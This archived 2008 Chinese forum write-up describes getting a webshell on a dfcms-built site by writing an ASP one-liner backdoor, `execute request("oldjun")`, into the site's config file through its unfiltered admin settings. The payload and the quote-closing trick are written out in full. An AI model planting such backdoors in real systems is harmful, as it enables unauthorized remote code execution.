@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>dfcms后台拿webshell，只谈思路</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>dfcms后台拿webshell，只谈思路</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2008-08-30 21:56:54
+
+<br>
+
+浏览：3784
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">dfcms后台拿webshell，只谈思路</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2008-08-30 21:56:54</span>
+<span class="meta_comments"><a href="articles-1283.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3784</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">下午群里人扔出个网站：<a href="https://www.t00ls.com/" target="_blank">http://www.sz-zxdz.com</a>，深圳某骗子公司的网站，mop大杂烩（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdzh.mop.com%2Ftopic%2FreadSub_8736802_0_0.html" target="_blank">http://dzh.mop.com/topic/readSub_8736802_0_0.html</a>）上公布的一个骗子站点，然后他给出后台地址与用户名密码，让大家帮忙拿webshell，我无聊中，于是决定帮他看看。通过后台看出该网站由dfcms构建，不过我没听说过这个cms...<br>
+<br>
+群里很多人都在看，大家的目标都在那个上传以及fckeditor上，貌似还有ewebeditor，不过没登录地址，我开始也以为这个这是很古老版本的fckeditor，可以直接上传的，后来根据他们的反应，肯定不行；再看看后台那upload的源文件，没有filepath，十有八九是提交页面定义的filepath，对filename的审核我没看到源代码，所以我决定放弃这条线索。<br>
+<br>
+整理下思路：前台我没看，不过既然大家这么忙活，肯定不是mssql了，既然是acc，思路很少的，上传用不起来，只剩两个思路了：1.暴库，如果是asp后缀的库，shell直接来了；2.写入，很多网站提供写入配置文件的，比如早年我搞得风讯。于是我仔细检查了下，没暴出库，我却找到了可以写配置文件的地方。虽然可以写，但还是别瞎写，记得曾经，看到一处可写，就直接写了&lt;%execute request("oldjun")%&gt;，结果网站一下子报错，所有功能都用不起来了，因为之前&lt;%还没闭合呢，而且说不定有过滤。<br>
+<br>
+这个站究竟该怎么写，我也不敢乱写，百度了下这款CMS，同版本的源码下下来看了下，居然没有过滤，那就简单了，原来第一句话是这样的：<div id="code0"><pre><code class="vb">c_name&nbsp; &nbsp; &nbsp; &nbsp; ="鼎峰企业智能建站系统ASP版官方网站"</code></pre></div>后台直接写入：<div id="code1"><pre><code class="vb">"%&gt;&lt;%execute request("oldjun")%&gt;&lt;%a="</code></pre></div>就成功闭合了：<div id="code2"><pre><code class="vb">c_name&nbsp; &nbsp; &nbsp; &nbsp; ="鼎峰企业智能建站系统ASP版官方网站"%&gt;&lt;%execute request("oldjun")%&gt;&lt;%a=""</code></pre></div>如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/1705111556fb57f80f61530355.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/1705111556fb57f80f61530355.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+于是，网站就拿下了：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/17051115565412587bfcd100d0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/17051115565412587bfcd100d0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+本文无任何技术含量，纯粹提醒大家，渗透的时候不要忘了各个细节，想拿shell很多路可以走～最后鄙视下骗子，坏人终究会有报应的～</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
